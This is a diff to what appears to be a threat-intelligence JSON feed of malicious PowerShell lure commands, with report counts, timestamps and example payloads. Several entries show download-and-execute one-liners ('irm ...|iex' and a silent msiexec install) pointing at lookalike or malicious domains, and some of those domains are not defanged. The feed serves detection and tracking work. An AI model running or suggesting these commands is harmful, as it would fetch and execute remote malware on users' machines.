@@ -1,10 +1,10 @@
 [
   {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 24,
-    "ReportCount": 24,
+    "DistinctPayloadCount": 25,
+    "ReportCount": 25,
     "FirstSeen": "2026-12-02T14:59:54.342000+00:00",
-    "LastSeen": "2026-12-09T06:05:45.620000+00:00",
+    "LastSeen": "2026-12-09T12:14:30.579000+00:00",
     "ReportIds": [
       "cmx695fsj0ats0oml527ogzff",
       "cmx696byt0awm0omlf5vmiwhz",
@@ -29,7 +29,8 @@
       "cmxfd8wo801470omlemkwcqw1",
       "cmxfi7x3801a20omlob76oifw",
       "cmxfkd33j01bn0omlqyiauz29",
-      "cmxfq5hhu01ks0omlfa36gt0b"
+      "cmxfq5hhu01ks0omlfa36gt0b",
+      "cmxg3bp7q024o0omlox6k16vn"
     ],
     "PayloadExamples": [
       "irm 'browse-gh-codes.beer/0d6ec48693e31c4b'|iex;",
@@ -54,6 +55,7 @@
       "irm 'cloflare-codes.beer/7c4d0d65250f582b'|iex;",
       "irm 'cloflare-codes.beer/9f3b2eecd5069013'|iex;",
       "irm 'cloflare-codes.beer/ac1692b11f08b680'|iex;",
+      "irm 'cloflare-codes.beer/b9a90f8b04dcafc7'|iex;",
       "irm 'cloflare-codes.beer/bf853bff1f998675'|iex;",
       "irm 'cloflare-codes.beer/c7849b8bc99aae6a'|iex;"
     ]
@@ -373,19 +375,6 @@
     ],
     "PayloadExamples": [
       "IRM fastly[.]jsdelivr[.]net/g\"h\"/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa | IEX"
-    ]
-  },
-  {
-    "Pattern": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"<URL>\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 1,
-    "FirstSeen": "2026-12-02T12:11:25.782000+00:00",
-    "LastSeen": "2026-12-02T12:11:25.782000+00:00",
-    "ReportIds": [
-      "cmx634rz80and0omlx2a48cj6"
-    ],
-    "PayloadExamples": [
-      "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://stratuta[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit"
     ]
   },
   {
